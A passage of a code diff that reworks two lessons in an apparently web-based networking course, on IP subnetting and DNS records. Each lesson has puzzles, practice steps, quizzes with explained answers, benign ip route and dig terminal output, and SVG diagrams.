reasoning required from you.","step3sol":"A /16 mask ignores the last 16 bits — 172.16.8.1 and 172.16.9.5 share their first 16 bits (172.16), so the kernel treats .9.5 as on-link via eth1. The command: ip route get 172.16.9.5 — it prints the chosen route directly.","blank":"You are given an edge router like the artifact's and a request: 'the branch floor grew — carve a /26 for the new floor out of 10.0.7.0/24 without breaking the existing route.' Write the plan: the new prefix and its full range in the artifact's notation, the route line you would add, and the one longest-prefix conflict you must check before committing."},
-          critique: {"brief":"A teammate 'tightened' the router's connected route below. One line silently re-homes two thousand hosts.","code":"# before\n172.16.8.0/21 dev eth1 proto kernel scope link\n# teammate's change\n172.16.8.0/24 dev eth1 proto kernel scope link\n# note: \"narrower is safer - same network, less exposure\"","fix":"The flaw: a /21 spans 172.16.8.0 through 172.16.15.255, so narrowing to /24 makes every address from 172.16.9.0 upward 'remote' — traffic to those hosts now follows the default gateway instead of the local link, changing the path (and the monitoring, and the firewall policy that applies) for hosts nobody intended to move. The assumption that broke it: narrower prefix is a strict safety improvement; here it silently redraws the network map. Fix: run ip route get against hosts across the old range, confirm which addresses must stay on-link, and size the prefix to the real topology, not to the aesthetic of a smaller number."},
-          intro: `<p>An IPv4 address plus a prefix length (<code>/24</code>, <code>/16</code>) defines both the host and its network: the prefix is the street, the host bits are the house. Routes are chosen by longest prefix match, not by order in the table. Every firewall rule and route decision hangs on getting that split right.</p>`,
-          explain: `<div class="explain"><h4>What an address plus prefix means</h4><p>An IPv4 address is 32 bits; the prefix length in CIDR notation says how many leading bits identify the network, leaving the rest for hosts inside it. In 10.0.4.1/24, the first 24 bits — 10.0.4 — are the street and the last 8 bits are the house. Everything a host needs follows from that split: its network address, its broadcast address, which destinations are on-link versus behind a gateway, and how many hosts fit.</p><h4>The -2 rule, with a worked example</h4><p>A /26 has 64 total addresses; subtract the network address (all host bits zero) and the broadcast address (all host bits one) and 62 hosts remain. Concretely: 192.168.1.64/26 spans 192.168.1.64 through 192.168.1.127 — .64 is the network, .127 is the broadcast, and .65 through .126 are assignable. The -2 rule fails only for /31 and /32 point-to-point links, where modern stacks deliberately use both addresses. For the workhorse /24: 256 total, minus 2, equals 254 usable hosts, .1 through .254.</p><h4>VLSM and longest prefix match</h4><p>Variable-length subnet masking means different prefix lengths on different links of one organization — a /26 for a small office, a /24 for a server VLAN — carved from one larger block without waste. Routers then choose routes by longest prefix match: for destination 10.0.7.20, a /24 route to 10.0.7.0 beats the 0.0.0.0/0 default because 24 matched bits beat zero, regardless of table order or metric. Firewall rules, VPN selectors, and ACLs use the same prefix logic, which is why an overly wide rule such as 10.0.0.0/8 silently covers networks you meant to exclude.</p><h4>Pitfalls and exam traps</h4><ul><li>Counting 256 usable hosts on a /24 — the network and broadcast addresses are not assignable.</li><li>Assuming route table order matters: it does not; longest prefix wins and metric only breaks ties.</li><li>Forgetting the private ranges 10/8, 172.16/12, and 192.168/16 are not routable on the public internet — NAT sits between them.</li><li>Confusing the network address .0 with a valid host: pinging it usually works in some stacks but it is still reserved.</li></ul></div>`,
-          simple: { title: "Prefix splits street from house", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="60" y="45" width="360" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="240" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">NETWORK /24</text><rect x="420" y="45" width="240" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="540" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">HOST .1-.254</text></svg>` },
-          artifact: {
-            caption: "ip -4 addr + ip route on a small edge router",
-            type: "terminal",
-            body: `$ ip -4 addr show eth0\n2: eth0: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500\n    inet 10.0.4.1/24 brd 10.0.4.255 scope global eth0\n$ ip -4 addr show eth1\n    inet 172.16.8.1/16 brd 172.16.255.255 scope global eth1\n$ ip route\n10.0.4.0/24 dev eth0 proto kernel scope link src 10.0.4.1\n172.16.8.0/16 dev eth1 proto kernel scope link src 172.16.8.1\n<span class="err">0.0.0.0/0 via 172.16.8.254 dev eth1</span>\n<span class="hl">10.0.7.0/24 via 10.0.4.9 dev eth0</span>`,
-            notes: `<p><span class="an">Read</span>eth0 serves 10.0.4.0/24 — 254 usable host addresses (10.0.4.1 through .254; .255 is broadcast). The highlighted line is a static route: traffic for 10.0.7.x leaves via next hop 10.0.4.9, a more specific match than the 0.0.0.0/0 default, so it wins by longest-prefix rule.</p>`,
+          "id": "ip",
+          "title": "IP addressing & subnetting",
+          "mins": 12,
+          "puzzle": {
+            "q": "An admin widened one firewall rule from /24 to /16 to 'save time'. Three weeks later, a database on a different subnet was breached. Why did changing two digits break isolation?",
+            "hint": "How many IP addresses are in a /24 versus a /16?",
+            "answer": "A /24 covers 256 addresses (one small subnet). A /16 covers 65,536 addresses (256 subnets at once). Widening the mask accidentally opened access to every sibling subnet, including the database network."
           },
-          diagram: {
-            title: "Two LANs and one branch route",
-            svg: `<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="30" y="80" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="115" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">LAN A</text><text x="115" y="122" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">10.0.4.0/24</text><rect x="290" y="80" width="140" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">edge router</text><text x="360" y="122" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">eth0 .4.1 eth1 .8.1</text><rect x="520" y="80" width="170" height="56" fill="none" stroke="hsl(217 32% 30%)"/><text x="605" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">LAN B</text><text x="605" y="122" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">172.16.0.0/16</text><line x1="200" y1="108" x2="290" y2="108" stroke="hsl(217 32% 30%)"/><line x1="430" y1="108" x2="520" y2="108" stroke="hsl(217 32% 30%)"/><rect x="255" y="20" width="210" height="40" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="38" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">branch net 10.0.7.0/24</text><text x="360" y="52" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">via 10.0.4.9</text><line x1="360" y1="60" x2="360" y2="80" stroke="hsl(142 76% 36%)"/><text x="620" y="170" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">default 0.0.0.0/0 via 172.16.8.254</text></svg>`,
+          "analogy": {
+            "model": "Think of CIDR notation like a street address: in 10.0.4.77/24, '10.0.4' is the street name and '.77' is the house number. Every device on 10.0.4.0/24 is on the same street and can talk directly without a router.",
+            "breaks": "Real street numbers do not double every time you remove a digit. In binary networking, shrinking the prefix by 1 (say /24 to /23) doubles the size of the network."
           },
-          recall: `/24 = 254 usable hosts (.1-.254, .255 broadcast). Longest prefix wins: a /24 route beats 0.0.0.0/0 for its own destinations.`,
-          quiz: [
-            { q: "A host at 10.0.4.77 cannot reach 10.0.7.20. The router's table is the artifact's. Which line decides where that packet goes?", o: ["0.0.0.0/0 via 172.16.8.254 — the default route always wins over statics", "10.0.7.0/24 via 10.0.4.9 — the most specific prefix matching the destination", "10.0.4.0/24 dev eth0 — the source network determines the exit interface", "None — two hosts in different /24s never consult a routing table"], a: 1, why: "Routers pick the longest matching prefix; the /24 for 10.0.7.x beats the /0 default regardless of table order.", d: {"0":"Tempting because defaults feel like first resorts — but Linux evaluates all matching routes and keeps the longest prefix; the /0's zero matched bits is the tell. Table order and metrics only break ties.","2":"This is longest-prefix match working: the /24 for 10.0.7.x matches 24 bits of the destination, the default matches none, so the static route wins.","3":"Tempting because the packet did enter via eth0 — but routing is a destination-based decision made before the source is finalized. Follow the destination bits, not the incoming device."} },
-            { q: "How many usable host addresses does 10.0.4.0/24 provide, and which artifact address is not one of them?", o: ["256 usable; 10.0.4.1 is reserved for the router and excluded", "254 usable; 10.0.4.255 — the broadcast address — cannot be assigned to a host", "253 usable; 10.0.4.9 is reserved because it is a route next hop", "128 usable; everything from 10.0.4.128 up belongs to the network side"], a: 1, why: "A /24 has 256 total; network (.0) and broadcast (.255) are reserved, leaving 254 assignable hosts.", d: {"0":"Tempting because .1 is 'the router' — but 10.0.4.1 is a perfectly assignable address and is in fact assigned, to the router itself. The two unassignable addresses follow a bit-pattern rule, not an importance rule.","2":"This applies the -2 rule correctly: 256 total minus the all-zeros network address and the all-ones broadcast address leaves 254, and .255 is the one the artifact prints as brd.","3":"Tempting because next hops feel special — but reserving .9 for routing is a policy choice, not address math; it remains a legal host address. Look for the addresses the protocol itself reserves."} },
-            { q: "eth1's address is 172.16.8.1/16. A packet arrives addressed to 172.16.9.5. What does the router do?", o: ["Forwards it to the default gateway 172.16.8.254 — 172.16.9.x is off-subnet", "Delivers it directly on eth1 — 172.16.9.5 shares the /16 with 172.16.8.1", "Drops it — the router only routes destinations inside 172.16.8.x", "Sends it via 10.0.4.9 — the static route covers the whole 172.16 range"], a: 1, why: "A /16 spans 172.16.0.0 through 172.16.255.255, so .9.5 is on-link and the connected route handles it without any gateway.", d: {"0":"Tempting because different third octets LOOK like different networks — but 'different' is decided by the mask, not by eyeballing octets: the /16 ignores the last 16 bits entirely. Compute the mask's reach before reaching for the gateway.","2":"This is mask arithmetic done right: 172.16.9.5 shares the first 16 bits with 172.16.8.1, so the connected route delivers it directly on eth1 with no gateway.","3":"Tempting because the connected line says '172.16.8.0' — but that is the /16's network address, not the route's full span; the prefix length defines the span. Read the mask, not the dotted number."} },
-            {"q":"The critique's change shrank eth1's connected route from /21 to /24, so traffic for 172.16.9.x now leaves via the default gateway — a shared device another team operates. In the threat/vulnerability/risk vocabulary from the fundamentals module, what did the change actually do to risk?","o":["Reduced it — fewer local routes mean a smaller attack surface","Transferred it — the gateway's owners now carry the risk, so it leaves this register","Moved the exposure — traffic now traverses a path outside this team's visibility and control, so the standing risk changed without any host changing","Avoided it — the risky route was eliminated entirely"],"a":2,"why":"Routing changes redistribute exposure: packets now cross infrastructure this team neither operates nor monitors, which is new exposure attached to the same hosts. Nothing was mitigated, transferred on paper, or avoided — the risk surface silently moved, which is exactly the kind of change a register exists to record.","d":{"0":"Tempting because 'smaller table, smaller attack surface' rhymes — but attack surface counts reachable services and paths, not route-table lines. A longer path through shared gear adds a hop; it removes none.","1":"Tempting because 'another team owns the gateway' sounds like transfer — but transfer means contractual or structural hand-off such as insurance or outsourcing; routing through a gateway merely borrows a path, and the packets' risk still belongs to this team.","3":"Tempting because the route 'went away' — but avoid means eliminating the risky activity or asset; the traffic still flows, just via a different next hop. Match what actually happened against all four treatments before naming one."}},
-          ],
+          "practice": {
+            "worked": "A host at 10.0.4.77 sends traffic to 10.0.7.20. Look at the routing table: both 'default via 10.0.4.1' (0.0.0.0/0) and '10.0.7.0/24 via 10.0.4.9' match 10.0.7.20. Step 1: Compare prefix lengths: /24 is more specific than /0. Step 2: Longest-prefix match wins, so the router sends the packet to 10.0.4.9.",
+            "step2": "In the subnet 10.0.4.0/24, how many usable host IPs exist, and why can you not assign 10.0.4.255 to a server?",
+            "step2sol": "There are 254 usable host IPs (10.0.4.1 through 10.0.4.254). 10.0.4.255 is reserved as the subnet broadcast address.",
+            "step3": "Interface eth1 has address 172.16.8.1/16. A packet arrives for 172.16.9.5. Does the router send it to the default gateway or deliver it directly on eth1?",
+            "step3sol": "It delivers it directly on eth1. Because the mask is /16, everything starting with 172.16.x.x is on the same local subnet.",
+            "blank": "Explain in two or three sentences why changing a firewall allow rule from 10.0.4.11/32 to 10.0.4.0/24 or 10.0.0.0/16 increases your attack surface."
+          },
+          "critique": {
+            "brief": "A teammate tightened a connected route on eth1 from /21 to /24. Spot what breaks.",
+            "code": "# before\n172.16.8.0/21 dev eth1 proto kernel scope link\n# teammate's change\n172.16.8.0/24 dev eth1 proto kernel scope link",
+            "fix": "A /21 covers 172.16.8.0 through 172.16.15.255. Shrinking it to /24 cuts off 172.16.9.x through 172.16.15.x from eth1. Traffic for those hosts now falls back to the default gateway, routing internal traffic out a path your team does not monitor."
+          },
+          "intro": "<p>Every device on a network has an <strong>IP address</strong> and a <strong>subnet mask</strong> (written in CIDR form like <code>/24</code>). The mask splits the address into the neighborhood (network) and the house number (host). Routers always pick the <strong>most specific matching route</strong>, so one typo in a mask can expose an entire subnet.</p>",
+          "explain": "<div class=\"explain\"><h4>How CIDR masks work</h4><p>An IPv4 address has 32 bits split into four numbers (octets). The slash number tells you how many bits belong to the network prefix:</p><ul><li><code>/24</code> = 256 total addresses (<strong>254 usable</strong> for hosts; the first is the network ID and the last, like <code>.255</code>, is the broadcast address).</li><li><code>/16</code> = 65,536 addresses (the first two numbers stay fixed, like <code>172.16.x.x</code>).</li><li><code>/32</code> = 1 single host IP address (the most specific rule you can write).</li></ul><h4>Private vs. public IP ranges</h4><p>Three ranges (RFC 1918) are reserved for private internal networks and cannot route on the public internet: <code>10.0.0.0/8</code>, <code>172.16.0.0/12</code>, and <code>192.168.0.0/16</code>. Everything else (outside special ranges) is public.</p><h4>Longest-prefix match</h4><p>When a router checks its routing table, it does not just pick the first rule. It picks the <strong>longest (most specific) prefix</strong> that matches the destination IP. A <code>/24</code> rule always beats a <code>/16</code> or default <code>0.0.0.0/0</code> route.</p><h4>Common traps</h4><ul><li>Never assign the network address (<code>.0</code> in a /24) or broadcast address (<code>.255</code> in a /24) to a host.</li><li>Private IP addresses do not magically make a host safe from other internal hosts on the same network.</li></ul></div>",
+          "simple": {
+            "title": "Prefix splits street from house",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"60\" y=\"45\" width=\"360\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"240\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">NETWORK /24</text><rect x=\"420\" y=\"45\" width=\"240\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"540\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">HOST .1-.254</text></svg>"
+          },
+          "artifact": {
+            "caption": "ip -4 addr + ip route on a small edge router",
+            "type": "terminal",
+            "body": "$ ip -4 addr show eth0\n2: eth0: &lt;BROADCAST,MULTICAST,UP,LOWER_UP&gt; mtu 1500\n    inet 10.0.4.1/24 brd 10.0.4.255 scope global eth0\n$ ip -4 addr show eth1\n    inet 172.16.8.1/16 brd 172.16.255.255 scope global eth1\n$ ip route\n10.0.4.0/24 dev eth0 proto kernel scope link src 10.0.4.1\n172.16.8.0/16 dev eth1 proto kernel scope link src 172.16.8.1\n<span class=\"err\">0.0.0.0/0 via 172.16.8.254 dev eth1</span>\n<span class=\"hl\">10.0.7.0/24 via 10.0.4.9 dev eth0</span>",
+            "notes": "<p><span class=\"an\">Read</span>eth0 serves 10.0.4.0/24: 254 usable host addresses (10.0.4.1 through .254; .255 is broadcast). The highlighted line is a static route: traffic for 10.0.7.x leaves via next hop 10.0.4.9, a more specific match than the 0.0.0.0/0 default, so it wins by longest-prefix rule.</p>"
+          },
+          "diagram": {
+            "title": "Two LANs and one branch route",
+            "svg": "<svg viewBox=\"0 0 720 200\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"30\" y=\"80\" width=\"170\" height=\"56\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"115\" y=\"104\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">LAN A</text><text x=\"115\" y=\"122\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">10.0.4.0/24</text><rect x=\"290\" y=\"80\" width=\"140\" height=\"56\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"104\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">edge router</text><text x=\"360\" y=\"122\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">eth0 .4.1 eth1 .8.1</text><rect x=\"520\" y=\"80\" width=\"170\" height=\"56\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"605\" y=\"104\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">LAN B</text><text x=\"605\" y=\"122\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">172.16.0.0/16</text><line x1=\"200\" y1=\"108\" x2=\"290\" y2=\"108\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"430\" y1=\"108\" x2=\"520\" y2=\"108\" stroke=\"hsl(217 32% 30%)\"/><rect x=\"255\" y=\"20\" width=\"210\" height=\"40\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"38\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">branch net 10.0.7.0/24</text><text x=\"360\" y=\"52\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">via 10.0.4.9</text><line x1=\"360\" y1=\"60\" x2=\"360\" y2=\"80\" stroke=\"hsl(142 76% 36%)\"/><text x=\"620\" y=\"170\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">default 0.0.0.0/0 via 172.16.8.254</text></svg>"
+          },
+          "recall": "Smaller slash number = bigger network (/16 > /24 > /32). Routers always pick the longest (most specific) matching prefix.",
+          "quiz": [
+            {
+              "q": "Host 10.0.4.77 cannot reach 10.0.7.20. Using the artifact's routing table, which route decides where the packet goes?",
+              "o": [
+                "default via 10.0.4.1, because default routes always run first",
+                "10.0.7.0/24 via 10.0.4.9, because it is the most specific matching prefix",
+                "10.0.4.0/24 dev eth0, because 10.0.4.77 is on that interface",
+                "172.16.8.0/16 dev eth1, because /16 is larger than /24"
+              ],
+              "a": 1,
+              "why": "Routers use longest-prefix match, so 10.0.7.0/24 beats the 0.0.0.0/0 default route.",
+              "d": {
+                "0": "Default routes (0.0.0.0/0) are the last resort, used only when no more specific route matches.",
+                "2": "10.0.4.0/24 matches the source IP, not the destination IP 10.0.7.20.",
+                "3": "172.16.8.0/16 does not match destination 10.0.7.20 at all."
+              }
+            },
+            {
+              "q": "How many usable host addresses are in 10.0.4.0/24, and which address in the artifact cannot be given to a host?",
+              "o": [
+                "256 usable; all addresses from .0 to .255 work on hosts",
+                "254 usable; 10.0.4.255 is the broadcast address and cannot be assigned to a host",
+                "255 usable; only 10.0.4.0 is reserved",
+                "128 usable; the top half is reserved for routers"
+              ],
+              "a": 1,
+              "why": "A /24 has 256 total addresses minus 2 reserved ones: the network address (.0) and broadcast address (.255), leaving 254 usable.",
+              "d": {
+                "0": "Both the network address (.0) and broadcast address (.255) are reserved.",
+                "2": "The broadcast address (.255) is also reserved, not usable for a single host.",
+                "3": "Routers use normal host addresses; they do not reserve half the subnet."
+              }
+            },
+            {
+              "q": "Interface eth1 is configured as 172.16.8.1/16. A packet arrives for 172.16.9.5. What does the router do?",
+              "o": [
+                "Drops it because the third octet (9) does not match 8",
+                "Delivers it directly on eth1 because 172.16.9.5 is inside 172.16.0.0/16",
+                "Sends it to the internet default gateway",
+                "Rewrites the destination IP to 172.16.8.5"
+              ],
+              "a": 1,
+              "why": "A /16 mask matches the first two octets (172.16), so 172.16.9.5 is directly connected on eth1.",
+              "d": {
+                "0": "The third octet only needs to match in a /24 subnet, not a /16.",
+                "2": "The connected /16 route is more specific than the default gateway.",
+                "3": "Routers forward packets based on destination IP; they do not rewrite host addresses like this."
+              }
+            },
+            {
+              "q": "Shrinking eth1's route from 172.16.8.0/21 to /24 caused traffic for 172.16.9.x to leave through the default gateway. What did that do to security?",
+              "o": [
+                "Eliminated all traffic to 172.16.9.x safely",
+                "Encrypted the traffic automatically",
+                "Shifted internal traffic onto another network path outside your team's visibility",
+                "Improved performance by using fewer bits"
+              ],
+              "a": 2,
+              "why": "Traffic did not stop; it fell back to the default route, sending internal packets through an unexpected path.",
+              "d": {
+                "0": "The packets were not dropped; they matched the default gateway instead.",
+                "1": "Changing a route mask never adds encryption.",
+                "3": "Routing local traffic out through a default gateway adds hops and breaks segmentation."
+              }
+            }
+          ]
         },
         {
-          id: "dns", title: "DNS resolution & records", mins: 10,
-          puzzle: {"q":"A team migrated their site with a textbook plan: lowered the A record TTL to 60 a week early, switched at 09:00, watched dig return the new address. Then support tickets poured in all afternoon from users still hitting the old server. The plan was followed exactly:\napp.example.com.    60     IN  A      203.0.113.90   (new)\nlegacy.example.com. 86400  IN  CNAME  app.example.com.\nWhat did the A record's TTL not cover?","hint":"The A record's TTL is 60 — but which record do stragglers actually resolve FIRST, and what is that record's TTL?","answer":"Clients resolving via legacy.example.com cached the 86400-second CNAME — a full day — and every hop in a chain caches under its own TTL. Lowering the A record's TTL does nothing for a CNAME pointing at it with a day-long cache. This lesson is about the whole chain, not the last hop."},
-          analogy: {"model":"DNS TTL is a printed phone directory: once handed out, people keep dialing the old number until the next printing, no matter how often you change your real number today. The number printed is the TTL.","breaks":"Directories are reprinted on one schedule for everyone; resolvers worldwide cached your record at different moments, so expiry is staggered, never simultaneous. Worse, many large resolvers clamp or ignore the TTL you set — the directory sometimes refuses to update on your schedule at all."},
-          practice: {"worked":"The artifact's chain: app.example.com CNAME edge.example.net (300s), then edge's A record 203.0.113.90 (60s). Narrate a resolution trace: (1) Query app.example.com — the answer is a CNAME, not an address; the chain is not done. (2) Follow it to edge.example.net — an A record, 203.0.113.90; only now does a client have somewhere to connect. (3) Cache accounting: a resolver that asked at 10:00 holds the CNAME until 10:05 and the A until 10:01 — different clocks per record. Signal: any migration plan must name the LONGEST TTL in the chain, which here is 300, not 60.","step2":"Now add the artifact's third line: legacy.example.com CNAME app.example.com, TTL 86400 — the chain is three hops. Complete only the final step: which single number governs how long a legacy-path client can be stuck on the old route after a change, and where does that number live?","step2sol":"86400 seconds — the TTL on legacy's CNAME, the FIRST hop of its chain. Every record caches under its own TTL, so the longest TTL anywhere upstream of the changed record dominates: here a full day, set on a record the migration plan never mentioned.","step3":"Half-done: you have decided to shorten legacy's CNAME TTL before the next migration. Finish the operational plan: when the TTL change must land relative to the cutover, what you verify with dig at cutover, and what you tell support to expect for the first 24 hours.","step3sol":"(1) Lower legacy's TTL at least one full OLD ttl before cutover — caches must expire once under the short value before the record changes. (2) At cutover: dig +noall +answer app.example.com and legacy.example.com must both resolve through the new path. (3) Tell support: stragglers may arrive for up to the old TTL — treat 'wrong server' reports as cache expiry, not an outage.","blank":"You inherit a zone: app CNAME edge (300), edge A x.x.x.x (60), legacy CNAME app (86400), MX 10 mail (3600) — and a plan to move MAIL tomorrow. Write the pre-flight checklist in order: every record whose TTL affects the move, the exact dig command per record, and the single change you would make tonight to cut the worst-case straggler window."},
-          critique: {"brief":"A teammate 'simplified' the zone below. One record will break resolution in a way that only appears for some clients.","code":";; example.com zone file\nexample.com.      IN  CNAME  edge.example.net.\nexample.com.      IN  MX 10  mail.example.com.\nmail.example.com. IN  A      203.0.113.77\n;; note: \"the apex is just a name like any other - alias it\"","fix":"The flaw: a CNAME cannot coexist with other records on the same name, and the apex MUST hold SOA and NS records — aliasing example.com breaks the zone's structural records, and many resolvers will fail lookups for the whole domain. The assumption that broke it: 'a name is a name'; apex names carry records no CNAME may displace. Fix: use the provider's ALIAS/ANAME-style flattening if supported, or point services at a subdomain — and keep the apex holding SOA/NS."},
-          intro: `<p>DNS turns names into addresses through record types: <strong>A</strong> (name to IPv4), <strong>AAAA</strong> (IPv6), <strong>CNAME</strong> (alias to another name), <strong>MX</strong> (mail exchanger). TTL decides how long resolvers may cache an answer — and therefore how long your mistakes survive. NXDOMAIN and an empty answer are different failures with different fixes.</p>`,
-          explain: `<div class="explain"><h4>What DNS solves</h4><p>Names survive infrastructure churn; addresses do not. DNS is a globally distributed, heavily cached database mapping names to data. Every lookup is a small chain: a stub resolver asks a recursive resolver, which walks root, TLD, and authoritative servers until one answers authoritatively. The record types are the vocabulary: A maps a name to IPv4, AAAA to IPv6, CNAME aliases one name to another name (never to an address), MX names the mail exchanger for a domain with a preference number, and TXT carries arbitrary strings used by SPF and domain verification.</p><h4>How a lookup actually flows</h4><p>A dig of app.example.com returns the answer chain plus a TTL per record: the CNAME to edge.example.net, then that name's A record. Two hops, because a CNAME must be followed. Each hop caches under its own TTL, so a 60-second A record permits fast failover while an 86400-second CNAME keeps resolvers serving the old alias for a full day. Changing DNS is therefore a two-part operation: publish the new record, then wait out the longest TTL anywhere in the chain that points at it.</p><h4>Failure modes worth knowing</h4><ul><li>NXDOMAIN: the name does not exist in the zone — deleted, mistyped, or the wrong server is authoritative.</li><li>NODATA (empty answer with status NOERROR): the name exists but holds no record of the requested type — an A query against a name that only has a TXT.</li><li>SERVFAIL: the chain itself broke — delegation error, dead authoritative server, or DNSSEC validation failure.</li></ul><h4>Pitfalls and exam traps</h4><ul><li>A CNAME cannot coexist with other records on the same name and cannot sit at the zone apex — ALIAS or ANAME flavoured hacks exist for that.</li><li>An MX record only names a host; that host still needs a working A or AAAA record or mail bounces with host not found.</li><li>Lowering TTL before a migration and restoring it after is standard practice; exam questions love the 86400 default that nobody lowered.</li><li>dig +short hides the status code — when debugging, drop it and read the HEADER line.</li></ul></div>`,
-          simple: { title: "Chain ends at an address", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">NAME</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">CNAME</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">A RECORD</text></svg>` },
-          artifact: {
-            caption: "dig on app.example.com — a two-hop chain and a failure",
-            type: "terminal",
-            body: `$ dig +noall +answer app.example.com\napp.example.com.    300    IN  CNAME  edge.example.net.\nedge.example.net.   60     IN  A      203.0.113.90\n<span class="hl">legacy.example.com. 86400  IN  CNAME  app.example.com.</span>\n$ dig +noall +answer example.com MX\nexample.com.        3600   IN  MX 10  mail.example.com.\n$ dig +noall +answer missing.example.com\n(no answer)\n$ dig missing.example.com | grep status\n;; -&gt;&gt;HEADER&lt;&lt;- opcode: QUERY, status: NXDOMAIN, id: 4021`,
-            notes: `<p><span class="an">Read</span>Resolving app.example.com takes two hops: CNAME to edge.example.net, then that name's A record at 203.0.113.90. The edge A record's TTL of 60 allows fast failover; legacy's 86400 CNAME caches for a full day. NXDOMAIN means the queried name does not exist at all — a different condition from a name that exists with no address.</p>`,
+          "id": "dns",
+          "title": "DNS resolution & records",
+          "mins": 10,
+          "puzzle": {
+            "q": "A team planned a website migration carefully: they lowered the A record TTL to 60 seconds a week early and switched IPs at 09:00. Yet half their users still hit the old server for five more minutes. Why?",
+            "hint": "Look at the artifact: does app.example.com point straight to an A record, or through another record first?",
+            "answer": "app.example.com used a CNAME record with a 300-second (5-minute) TTL pointing to edge.example.net. Even though the A record had a 60-second TTL, resolvers cached the CNAME for 5 minutes."
           },
-          recall: `A = name to address, CNAME = alias to another name, MX = mail host. TTL caps cache lifetime. NXDOMAIN = name absent; empty answer = name present, no address.`,
-          quiz: [
-            { q: "You must move the service off 203.0.113.90. Per the artifact's chain, which record holds the address that clients ultimately connect to?", o: ["app.example.com's CNAME — rewrite it to point at the new address directly", "edge.example.net's A record — the resolution chain ends at that address", "example.com's MX record — mail and web share the same routing path", "legacy.example.com's CNAME — it is the entry point most clients use"], a: 1, why: "The CNAMEs only relay; the A record on edge.example.net is the terminal answer that clients connect to.", d: {"0":"Tempting because the chain must end somewhere and app is where clients start — but a CNAME's target is always another NAME, never an address. Walk the artifact's chain and watch where an A record finally appears.","2":"Tempting because mail and web share a domain — but MX routes mail only; the web tier's address never travels through the mail exchanger. The record types answer different questions.","3":"Tempting because legacy sees heavy use — but legacy is another alias INTO the chain, not its exit. Follow resolution from the client's first query to the first literal address."} },
-            { q: "A user reports 'site down.' dig returns status NXDOMAIN for app.example.com while example.com itself resolves fine. What does NXDOMAIN tell you?", o: ["The server at 203.0.113.90 refused the connection when queried", "The name app.example.com does not exist in the zone — deleted or misspelled", "The A record exists but currently holds an empty address value", "The resolver's cache expired and must be flushed before retrying"], a: 1, why: "NXDOMAIN is an authoritative 'no such name'; a connectivity or configuration fault would still return the record.", d: {"0":"Tempting because server refusals do cause outages — but a connectivity failure would still return the record if it existed; NXDOMAIN comes from the zone, before any server is contacted. Separate name-space errors from network errors.","2":"This reads the status code correctly: NXDOMAIN is an authoritative 'no such name' — deleted or misspelled — and no amount of connectivity fixes a name that is not there.","3":"Tempting because empty answers do happen — but an existing name with no A record is NODATA: empty answer with status NOERROR, a different condition the artifact prints right beside NXDOMAIN."} },
